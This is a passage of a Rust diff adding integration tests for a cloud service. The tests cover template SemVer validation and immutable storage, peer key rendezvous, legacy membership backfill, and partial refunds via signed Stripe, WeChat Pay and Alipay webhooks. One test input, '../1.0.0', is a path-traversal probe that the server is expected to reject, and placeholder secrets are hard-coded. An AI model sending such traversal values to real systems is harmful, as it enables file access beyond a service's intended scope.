+            .get(format!("{base}/v1/admin/audit-logs"))
+            .header("X-Admin-Secret", "admin_sec")
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert!(
+            logs["audit_logs"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .any(|l| l["action"] == "admin.template.unsuspend" && l["target_id"] == tpl_id)
+        );
+
+        // Now author can publish v1.1.0 cleanly!
+        let ok_v2 = client
+            .post(format!("{base}/v1/templates/{tpl_id}/versions"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "version": "1.1.0",
+                "changelog": "post-appeal release",
+                "tplpkg_b64": B64.encode(&pkg_v2)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert!(ok_v2.status().is_success());
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn iss16_strict_semver_and_immutable_content_addressed_template_object_keys() {
+        let (_dir, state, base, handle) = spawn_cloud("iss16-semver-keys").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (_uid, tok) = register_and_pay(&client, &base, "semver@iss16.test", true).await;
+        let pkg_a = make_spec_tplpkg("web", vec![("scaffold/README.md", b"build-1-bytes")]);
+        let pkg_b = make_spec_tplpkg("web", vec![("scaffold/README.md", b"build-2-bytes")]);
+        let pkg_c = make_spec_tplpkg("web", vec![("scaffold/README.md", b"duplicate-overwrite-try")]);
+
+        // 1. Invalid SemVer strings MUST be rejected 400 Bad Request
+        for invalid in ["1.0.0_build.1", "01.0.0", "v1.0.0", "1.0", "../1.0.0"] {
+            let bad = client
+                .post(format!("{base}/v1/templates"))
+                .bearer_auth(&tok)
+                .json(&serde_json::json!({
+                    "slug": "bad-ver",
+                    "name": "Bad Version",
+                    "profile": "web",
+                    "visibility": "free_public",
+                    "version": invalid,
+                    "tplpkg_b64": B64.encode(&pkg_a)
+                }))
+                .send()
+                .await
+                .unwrap();
+            assert_eq!(
+                bad.status(),
+                StatusCode::BAD_REQUEST,
+                "invalid SemVer `{invalid}` should return 400"
+            );
+        }
+
+        // 2. Publish 1.0.0+1 (bytes A), acquire its signed CDN URL
+        let pub_a: serde_json::Value = client
+            .post(format!("{base}/v1/templates"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "slug": "immutable-tpl",
+                "name": "Immutable Template",
+                "profile": "web",
+                "visibility": "free_public",
+                "version": "1.0.0+1",
+                "tplpkg_b64": B64.encode(&pkg_a)
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let tpl_id = pub_a["template_id"].as_str().unwrap().to_string();
+
+        let acq_a: serde_json::Value = client
+            .post(format!("{base}/v1/templates/{tpl_id}/acquire"))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let dl_a = acq_a["download_url"].as_str().unwrap().to_string();
+
+        // 3. Publish 1.0.0+2 (bytes B) and reject underscore version on /versions
+        let bad_v = client
+            .post(format!("{base}/v1/templates/{tpl_id}/versions"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "version": "1.0.0_build.2",
+                "tplpkg_b64": B64.encode(&pkg_b)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_v.status(), StatusCode::BAD_REQUEST);
+
+        let pub_b = client
+            .post(format!("{base}/v1/templates/{tpl_id}/versions"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "version": "1.0.0+2",
+                "tplpkg_b64": B64.encode(&pkg_b)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert!(pub_b.status().is_success());
+
+        // 4. Duplicate 1.0.0+1 attempt returns 409 and MUST NOT overwrite historical bytes A!
+        let dup_a = client
+            .post(format!("{base}/v1/templates/{tpl_id}/versions"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({
+                "version": "1.0.0+1",
+                "tplpkg_b64": B64.encode(&pkg_c)
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(dup_a.status(), StatusCode::CONFLICT);
+
+        // 5. Historical 1.0.0+1 bytes A AND new 1.0.0+2 bytes B are BOTH intact and stored under immutable UUID keys!
+        let got_a = client
+            .get(format!("{base}{dl_a}"))
+            .send()
+            .await
+            .unwrap()
+            .bytes()
+            .await
+            .unwrap();
+        assert_eq!(got_a.as_ref(), pkg_a.as_slice());
+
+        let acq_b: serde_json::Value = client
+            .post(format!("{base}/v1/templates/{tpl_id}/acquire"))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let got_b = client
+            .get(format!("{base}{}", acq_b["download_url"].as_str().unwrap()))
+            .send()
+            .await
+            .unwrap()
+            .bytes()
+            .await
+            .unwrap();
+        assert_eq!(got_b.as_ref(), pkg_b.as_slice());
+
+        let paths: Vec<String> = {
+            let conn = state.db.conn.lock().unwrap();
+            let mut stmt = conn
+                .prepare("SELECT file_path FROM template_versions WHERE template_id = ?1")
+                .unwrap();
+            stmt.query_map(params![tpl_id], |r| r.get::<_, String>(0))
+                .unwrap()
+                .map(|r| r.unwrap())
+                .collect()
+        };
+        assert_eq!(paths.len(), 2);
+        assert_ne!(paths[0], paths[1]);
+        for p in &paths {
+            assert!(
+                p.contains(&format!("templates/{tpl_id}/ver_")) && p.ends_with(".tplpkg"),
+                "expected immutable content-addressed key path, got: {p}"
+            );
+        }
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn iss17_rendezvous_exchanges_peer_public_keys() {
+        let (_dir, _state, base, handle) = spawn_cloud("iss17-rendezvous-pk").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (u1, tok1) = register_and_pay(&client, &base, "peer1@iss17.test", true).await;
+        let (u2, tok2) = register_and_pay(&client, &base, "peer2@iss17.test", true).await;
+
+        let sp: serde_json::Value = client
+            .post(format!("{base}/v1/shared-projects"))
+            .bearer_auth(&tok1)
+            .json(&serde_json::json!({ "name": "E2EE Peer Keys" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let sp_id = sp["shared_project_id"].as_str().unwrap().to_string();
+
+        let add = client
+            .post(format!("{base}/v1/shared-projects/{sp_id}/members"))
+            .bearer_auth(&tok1)
+            .json(&serde_json::json!({ "email_or_id": "peer2@iss17.test" }))
+            .send()
+            .await
+            .unwrap();
+        assert!(add.status().is_success());
+
+        // Peer 1 registers its Ed25519 public_key_b64
+        let pk1 = B64.encode(b"peer1_ed25519_pubkey_32bytes_001");
+        let pk2 = B64.encode(b"peer2_ed25519_pubkey_32bytes_002");
+
+        let r1: serde_json::Value = client
+            .post(format!("{base}/v1/shared-projects/{sp_id}/rendezvous"))
+            .bearer_auth(&tok1)
+            .json(&serde_json::json!({
+                "node_id": "node_1",
+                "direct_addrs": ["127.0.0.1:9001"],
+                "public_key_b64": pk1
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(r1["ok"], true);
+
+        // Peer 2 registers its public_key_b64 and inspects Peer 1's key
+        let r2: serde_json::Value = client
+            .post(format!("{base}/v1/shared-projects/{sp_id}/rendezvous"))
+            .bearer_auth(&tok2)
+            .json(&serde_json::json!({
+                "node_id": "node_2",
+                "direct_addrs": ["127.0.0.1:9002"],
+                "public_key_b64": pk2
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let peers = r2["peers"].as_array().unwrap();
+        assert_eq!(peers.len(), 2);
+        let p1 = peers.iter().find(|p| p["user_id"] == u1).unwrap();
+        let p2 = peers.iter().find(|p| p["user_id"] == u2).unwrap();
+        assert_eq!(p1["public_key_b64"], pk1);
+        assert_eq!(p2["public_key_b64"], pk2);
+
+        // Re-announcing without public_key_b64 preserves previously stored public_key_b64
+        let r1_again: serde_json::Value = client
+            .post(format!("{base}/v1/shared-projects/{sp_id}/rendezvous"))
+            .bearer_auth(&tok1)
+            .json(&serde_json::json!({
+                "node_id": "node_1",
+                "direct_addrs": ["127.0.0.1:9011"]
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let p1_again = r1_again["peers"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .find(|p| p["user_id"] == u1)
+            .unwrap();
+        assert_eq!(p1_again["public_key_b64"], pk1);
+
+        handle.abort();
+    }
+
+    fn build_alipay_signed_form(
+        mut params: std::collections::BTreeMap<String, String>,
+    ) -> Vec<(String, String)> {
+        use crate::payment_providers::test_keys::PLATFORM_PKCS8_PRIV;
+        let content = payment_providers::alipay_notify_sign_content(&params);
+        let sig = payment_providers::rsa_sha256_sign_b64(PLATFORM_PKCS8_PRIV, content.as_bytes())
+            .unwrap();
+        params.insert("sign_type".to_string(), "RSA2".to_string());
+        params.insert("sign".to_string(), sig);
+        params.into_iter().collect()
+    }
+
+    fn build_wechat_v3_signed_envelope(
+        api_v3_key: &str,
+        event_type: &str,
+        aad: &str,
+        aead_nonce: &str,
+        resource_json: &serde_json::Value,
+        now_ts: i64,
+        hdr_nonce: &str,
+    ) -> (Vec<u8>, String) {
+        use crate::payment_providers::test_keys::PLATFORM_PKCS8_PRIV;
+        let plain = serde_json::to_vec(resource_json).unwrap();
+        let ct = payment_providers::wechat_aead_aes_256_gcm_encrypt(
+            api_v3_key, aead_nonce, aad, &plain,
+        )
+        .unwrap();
+        let env = serde_json::to_vec(&serde_json::json!({
+            "id": format!("EV-WX-{}", Uuid::new_v4().simple()),
+            "event_type": event_type,
+            "resource_type": "encrypt-resource",
+            "resource": {
+                "algorithm": "AEAD_AES_256_GCM",
+                "ciphertext": ct,
+                "associated_data": aad,
+                "nonce": aead_nonce
+            }
+        }))
+        .unwrap();
+        let mut msg = format!("{now_ts}\n{hdr_nonce}\n").into_bytes();
+        msg.extend_from_slice(&env);
+        msg.push(b'\n');
+        let sig = payment_providers::rsa_sha256_sign_b64(PLATFORM_PKCS8_PRIV, &msg).unwrap();
+        (env, sig)
+    }
+
+    #[tokio::test]
+    async fn r10_legacy_membership_and_topup_preserved_on_renewal_and_startup_backfill() {
+        let (_dir, state, base, handle) = spawn_cloud("r10-legacy-backfill").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        // Register user WITHOUT paying via new ledger, then seed legacy memberships (730d) & relay_quotas (topup=222222) directly.
+        let (uid, tok) = register_and_pay(&client, &base, "legacy@r10.test", false).await;
+        {
+            let conn = state.db.conn.lock().unwrap();
+            let now = Utc::now();
+            let exp_730 = (now + chrono::Duration::days(730)).to_rfc3339();
+            let now_str = now.to_rfc3339();
+            conn.execute(
+                "INSERT INTO memberships (user_id, status, expires_at, updated_at)
+                 VALUES (?1, 'active', ?2, ?3)",
+                params![uid, exp_730, now_str],
+            )
+            .unwrap();
+            conn.execute(
+                "INSERT INTO relay_quotas (user_id, included_remaining_bytes, topup_remaining_bytes, total_used_bytes, updated_at)
+                 VALUES (?1, 500000, 222222, 100, ?2)
+                 ON CONFLICT(user_id) DO UPDATE SET
+                   included_remaining_bytes = 500000,
+                   topup_remaining_bytes = 222222,
+                   total_used_bytes = 100,
+                   updated_at = ?2",
+                params![uid, now_str],
+            )
+            .unwrap();
+            // Confirm ledger tables have ZERO rows for this legacy user.
+            let g_cnt: i64 = conn
+                .query_row(
+                    "SELECT COUNT(*) FROM membership_grants WHERE user_id = ?1",
+                    params![uid],
+                    |r| r.get(0),
+                )
+                .unwrap();
+            let b_cnt: i64 = conn
+                .query_row(
+                    "SELECT COUNT(*) FROM quota_topup_batches WHERE user_id = ?1",
+                    params![uid],
+                    |r| r.get(0),
+                )
+                .unwrap();
+            assert_eq!(g_cnt, 0);
+            assert_eq!(b_cnt, 0);
+        }
+
+        // 1. User buys annual membership -> expiry MUST become ~1095 days (730 + 365), NOT 365!
+        let chk_mem: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "sandbox" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        settle_order_internal(&client, &base, chk_mem["order_id"].as_str().unwrap(), None).await;
+
+        let me_after_mem: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_after_mem["is_paid_member"], true);
+        let exp_dt = chrono::DateTime::parse_from_rfc3339(
+            me_after_mem["membership_expires_at"].as_str().unwrap(),
+        )
+        .unwrap()
+        .with_timezone(&Utc);
+        let rem_days = (exp_dt - Utc::now()).num_days();
+        assert!(
+            (1093..=1096).contains(&rem_days),
+            "expected ~1095 days (730 legacy + 365 renewal), got {rem_days}"
+        );
+        assert_eq!(
+            me_after_mem["relay_included_bytes"].as_i64().unwrap(),
+            db::ONE_TB_BYTES + 500_000
+        );
+
+        // 2. User buys 1TB top-up -> topup_remaining_bytes MUST be ONE_TB_BYTES + 222222 (old balance NEVER lost)!
+        let chk_top: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({ "sku": "relay_topup_1tb_3usd", "provider": "sandbox" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        settle_order_internal(&client, &base, chk_top["order_id"].as_str().unwrap(), None).await;
+
+        let me_after_top: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(
+            me_after_top["relay_topup_bytes"].as_i64().unwrap(),
+            db::ONE_TB_BYTES + 222_222
+        );
+
+        // 3. Startup backfill on upgrading a legacy SQLite file is idempotent across re-opens.
+        let upg_dir = TempDir::new("r10-startup-upg");
+        let upg_path = upg_dir.0.join("pre0004.sqlite");
+        {
+            let conn = rusqlite::Connection::open(&upg_path).unwrap();
+            let now = Utc::now();
+            let now_str = now.to_rfc3339();
+            let exp_730 = (now + chrono::Duration::days(730)).to_rfc3339();
+            conn.execute_batch(
+                "CREATE TABLE users (id TEXT PRIMARY KEY, email TEXT NOT NULL UNIQUE, password_hash TEXT NOT NULL, created_at TEXT NOT NULL);
+                 CREATE TABLE memberships (user_id TEXT PRIMARY KEY REFERENCES users(id), status TEXT NOT NULL, expires_at TEXT NOT NULL, updated_at TEXT NOT NULL);
+                 CREATE TABLE relay_quotas (user_id TEXT PRIMARY KEY REFERENCES users(id), included_remaining_bytes INTEGER NOT NULL DEFAULT 0, topup_remaining_bytes INTEGER NOT NULL DEFAULT 0, total_used_bytes INTEGER NOT NULL DEFAULT 0, updated_at TEXT NOT NULL);
+                 CREATE TABLE billing_orders (order_id TEXT PRIMARY KEY, user_id TEXT NOT NULL, sku TEXT NOT NULL, amount_cents INTEGER NOT NULL, status TEXT NOT NULL, created_at TEXT NOT NULL);
+                 CREATE TABLE templates (id TEXT PRIMARY KEY, owner_user_id TEXT NOT NULL, slug TEXT NOT NULL, name TEXT NOT NULL, profile TEXT NOT NULL, visibility TEXT NOT NULL, latest_version TEXT NOT NULL, status TEXT NOT NULL, file_path TEXT NOT NULL, package_sha256 TEXT NOT NULL, description TEXT NOT NULL, created_at TEXT NOT NULL);",
+            )
+            .unwrap();
+            conn.execute(
+                "INSERT INTO users (id, email, password_hash, created_at) VALUES ('usr_leg1', 'leg1@test.dev', 'x', ?1)",
+                params![now_str],
+            )
+            .unwrap();
+            conn.execute(
+                "INSERT INTO memberships (user_id, status, expires_at, updated_at) VALUES ('usr_leg1', 'active', ?1, ?2)",
+                params![exp_730, now_str],
+            )
+            .unwrap();
+            conn.execute(
+                "INSERT INTO relay_quotas (user_id, included_remaining_bytes, topup_remaining_bytes, total_used_bytes, updated_at) VALUES ('usr_leg1', 777777, 222222, 0, ?1)",
+                params![now_str],
+            )
+            .unwrap();
+        }
+        for _ in 0..2 {
+            let db = CloudDb::open(&upg_path).unwrap();
+            let conn = db.conn.lock().unwrap();
+            let (gid, days, inc): (String, i64, i64) = conn
+                .query_row(
+                    "SELECT grant_id, days, included_remaining_bytes FROM membership_grants WHERE user_id = 'usr_leg1'",
+                    [],
+                    |r| Ok((r.get(0)?, r.get(1)?, r.get(2)?)),
+                )
+                .unwrap();
+            assert_eq!(gid, "mgr_legacy_usr_leg1");
+            assert!((729..=731).contains(&days));
+            assert_eq!(inc, 777_777);
+            let (bid, rem): (String, i64) = conn
+                .query_row(
+                    "SELECT batch_id, remaining_bytes FROM quota_topup_batches WHERE user_id = 'usr_leg1'",
+                    [],
+                    |r| Ok((r.get(0)?, r.get(1)?)),
+                )
+                .unwrap();
+            assert_eq!(bid, "bat_legacy_usr_leg1");
+            assert_eq!(rem, 222_222);
+        }
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn r11_s04_partial_refunds_preserve_entitlements_until_cumulative_full_refund() {
+        use crate::payment_providers::test_keys::{
+            MERCHANT_PKCS8_PRIV, PLATFORM_SPKI_PUB,
+        };
+
+        let api_v3_key = "wpmmcc_wechat_v3_key_32bytes_ok!";
+        let dir = TempDir::new("r11-partial-refunds");
+        let db = CloudDb::open(&dir.0.join("cloud.sqlite")).unwrap();
+        let state = CloudState::new(
+            db,
+            dir.0.join("storage"),
+            "bill_sec".into(),
+            "internal_sec".into(),
+            "cdn_sec".into(),
+            "admin_sec".into(),
+        )
+        .unwrap()
+        .with_alipay_rsa2_config(
+            None,
+            Some("2026000199998888".into()),
+            Some(MERCHANT_PKCS8_PRIV.into()),
+            Some(PLATFORM_SPKI_PUB.into()),
+            None,
+        )
+        .with_wechat_pay_v3_config(
+            None,
+            Some("1900009999".into()),
+            Some("wx9999888877776666".into()),
+            Some("SER_R11_01".into()),
+            Some(api_v3_key.into()),
+            Some(MERCHANT_PKCS8_PRIV.into()),
+            Some(PLATFORM_SPKI_PUB.into()),
+            None,
+        );
+        let (base, handle) = spawn_cloud_with_state(state).await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+        let now_ts = Utc::now().timestamp();
+
+        // 1. Stripe refund.updated partial (1 of 1500) + duplicate replay + cumulative completion (1499)
+        let (_u1, tok1) = register_and_pay(&client, &base, "p1@r11.test", false).await;
+        let chk1: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok1)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "stripe" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ord1 = chk1["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ord1, Some("pi_r11_01")).await;
+
+        let part1 = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_r11_ref1",
+            "type": "refund.updated",
+            "data": {
+                "object": {
+                    "id": "re_r11_part1",
+                    "status": "succeeded",
+                    "amount": 1,
+                    "payment_intent": "pi_r11_01"
+                }
+            }
+        }))
+        .unwrap();
+        let r_part1: serde_json::Value = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &part1))
+            .header("Content-Type", "application/json")
+            .body(part1.clone())
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(r_part1["action"], "partially_refunded");
+
+        // Replaying the exact same partial refund MUST be deduplicated without double-counting!
+        let r_part1_dup: serde_json::Value = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &part1))
+            .header("Content-Type", "application/json")
+            .body(part1)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(r_part1_dup["action"], "duplicate_partial_refund");
+
+        let me1_part: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok1)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me1_part["is_paid_member"], true);
+
+        let rcpt1_part: serde_json::Value = client
+            .get(format!("{base}/v1/billing/orders/{ord1}/receipt"))
+            .bearer_auth(&tok1)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(rcpt1_part["status"], "paid");
+        assert_eq!(rcpt1_part["refunded_amount_cents"], 1);
+        assert_eq!(rcpt1_part["refund_channel_status"], "partially_refunded");
+
+        // Second refund covering remaining 1499 cents completes full refund & revokes membership!
+        let part2 = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_r11_ref2",
+            "type": "refund.updated",
+            "data": {
+                "object": {
+                    "id": "re_r11_part2",
+                    "status": "succeeded",
+                    "amount": 1499,
+                    "payment_intent": "pi_r11_01"
+                }
+            }
+        }))
+        .unwrap();
+        let r_part2: serde_json::Value = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &part2))
+            .header("Content-Type", "application/json")
+            .body(part2)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(r_part2["action"], "refunded");
+
+        let me1_done: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok1)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me1_done["is_paid_member"], false);
+
+        // 2. Stripe charge.refunded cumulative amount_refunded = 1 -> stays paid; 1500 -> revokes!
+        let (_u2, tok2) = register_and_pay(&client, &base, "p2@r11.test", false).await;
+        let chk2: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok2)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "stripe" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ord2 = chk2["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ord2, Some("pi_r11_02")).await;
+
+        let ch_part = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_ch_part_1",
+            "type": "charge.refunded",
+            "data": {
+                "object": {
+                    "id": "ch_r11_02",
+                    "payment_intent": "pi_r11_02",
+                    "amount": 1500,
+                    "amount_refunded": 1,
+                    "refunded": false,
+                    "refunds": { "data": [{ "id": "re_ch_p1" }] }
+                }
+            }
+        }))
+        .unwrap();
+        let ch_part_resp: serde_json::Value = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &ch_part))
+            .header("Content-Type", "application/json")
+            .body(ch_part)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ch_part_resp["action"], "partially_refunded");
+
+        let me2_part: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok2)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me2_part["is_paid_member"], true);
+
+        let ch_full = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_ch_full_2",
+            "type": "charge.refunded",
+            "data": {
+                "object": {
+                    "id": "ch_r11_02",
+                    "payment_intent": "pi_r11_02",
+                    "amount": 1500,
+                    "amount_refunded": 1500,
+                    "refunded": true,
+                    "refunds": { "data": [{ "id": "re_ch_p2" }] }
+                }
+            }
+        }))
+        .unwrap();
+        let ch_full_resp: serde_json::Value = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &ch_full))
+            .header("Content-Type", "application/json")
+            .body(ch_full)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ch_full_resp["action"], "refunded");
+
+        let me2_done: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok2)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me2_done["is_paid_member"], false);
+
+        // 3. WeChat Pay v3 REFUND.SUCCESS partial (1 fen of 10800) -> stays paid; +10799 -> revokes!
+        let (_u3, tok3) = register_and_pay(&client, &base, "p3@r11.test", false).await;
+        let chk3: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok3)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "wechat_pay" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ord3 = chk3["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ord3, Some("wx_tx_r11_03")).await;
+
+        let (wx_p1_env, wx_p1_sig) = build_wechat_v3_signed_envelope(
+            api_v3_key,
+            "REFUND.SUCCESS",
+            "refund",
+            "wxpartn12345",
+            &serde_json::json!({
+                "mchid": "1900009999",
+                "out_trade_no": ord3,
+                "out_refund_no": "ref_wx_p1",
+                "refund_id": "503_r11_p1",
+                "refund_status": "SUCCESS",
+                "amount": { "total": 10800, "refund": 1 }
+            }),
+            now_ts,
+            "wxpart1hdr",
+        );
+        let wx_p1_resp: serde_json::Value = client
+            .post(format!("{base}/v1/billing/webhook/wechat"))
+            .header("Wechatpay-Timestamp", now_ts.to_string())
+            .header("Wechatpay-Nonce", "wxpart1hdr")
+            .header("Wechatpay-Signature", wx_p1_sig)
+            .header("Content-Type", "application/json")
+            .body(wx_p1_env)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(wx_p1_resp["action"], "partially_refunded");
+
+        let me3_part: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok3)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me3_part["is_paid_member"], true);
+
+        let (wx_p2_env, wx_p2_sig) = build_wechat_v3_signed_envelope(
+            api_v3_key,
+            "REFUND.SUCCESS",
+            "refund",
+            "wxpartn67890",
+            &serde_json::json!({
+                "mchid": "1900009999",
+                "out_trade_no": ord3,
+                "out_refund_no": "ref_wx_p2",
+                "refund_id": "503_r11_p2",
+                "refund_status": "SUCCESS",
+                "amount": { "total": 10800, "refund": 10799 }
+            }),
+            now_ts,
+            "wxpart2hdr",
+        );
+        let wx_p2_resp: serde_json::Value = client
+            .post(format!("{base}/v1/billing/webhook/wechat"))
+            .header("Wechatpay-Timestamp", now_ts.to_string())
+            .header("Wechatpay-Nonce", "wxpart2hdr")
+            .header("Wechatpay-Signature", wx_p2_sig)
+            .header("Content-Type", "application/json")
+            .body(wx_p2_env)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(wx_p2_resp["action"], "refunded");
+
+        let me3_done: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok3)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me3_done["is_paid_member"], false);
+
+        // 4. Alipay TRADE_CLOSED partial refund_fee=0.01 (1 fen of 10800) -> stays paid; +107.99 -> revokes!
+        let (_u4, tok4) = register_and_pay(&client, &base, "p4@r11.test", false).await;
+        let chk4: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok4)
+            .json(&serde_json::json!({ "sku": "membership_annual_15usd", "provider": "alipay" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let ord4 = chk4["order_id"].as_str().unwrap().to_string();
+        settle_order_internal(&client, &base, &ord4, Some("ali_tx_r11_04")).await;
+
+        let mut ali_p1 = std::collections::BTreeMap::new();
+        ali_p1.insert("app_id".into(), "2026000199998888".into());
+        ali_p1.insert("out_trade_no".into(), ord4.clone());
+        ali_p1.insert("trade_no".into(), "ali_tx_r11_04".into());
+        ali_p1.insert("trade_status".into(), "TRADE_CLOSED".into());
+        ali_p1.insert("out_biz_no".into(), "ali_part_1".into());
+        ali_p1.insert("refund_fee".into(), "0.01".into());
+        let ali_p1_resp = client
+            .post(format!("{base}/v1/billing/webhook/alipay"))
+            .form(&build_alipay_signed_form(ali_p1))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(ali_p1_resp.status(), StatusCode::OK);
+        assert_eq!(ali_p1_resp.text().await.unwrap(), "success");
+
+        let me4_part: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok4)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me4_part["is_paid_member"], true);
+
+        let mut ali_p2 = std::collections::BTreeMap::new();
+        ali_p2.insert("app_id".into(), "2026000199998888".into());
+        ali_p2.insert("out_trade_no".into(), ord4.clone());
+        ali_p2.insert("trade_no".into(), "ali_tx_r11_04".into());
+        ali_p2.insert("trade_status".into(), "TRADE_CLOSED".into());
+        ali_p2.insert("out_biz_no".into(), "ali_part_2".into());
+        ali_p2.insert("refund_fee".into(), "107.99".into());
+        let ali_p2_resp = client
+            .post(format!("{base}/v1/billing/webhook/alipay"))
+            .form(&build_alipay_signed_form(ali_p2))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(ali_p2_resp.status(), StatusCode::OK);
+        assert_eq!(ali_p2_resp.text().await.unwrap(), "success");
+
+        let me4_done: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok4)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me4_done["is_paid_member"], false);
+
+        handle.abort();
+    }
+
+    #[tokio::test]
+    async fn r12_non_sandbox_orders_reject_refund_without_live_gateway_502() {
+        let (_dir, _state, base, handle) = spawn_cloud("r12-strict-channel").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        for provider in ["stripe", "alipay", "wechat_pay"] {
+            let (_uid, tok) =
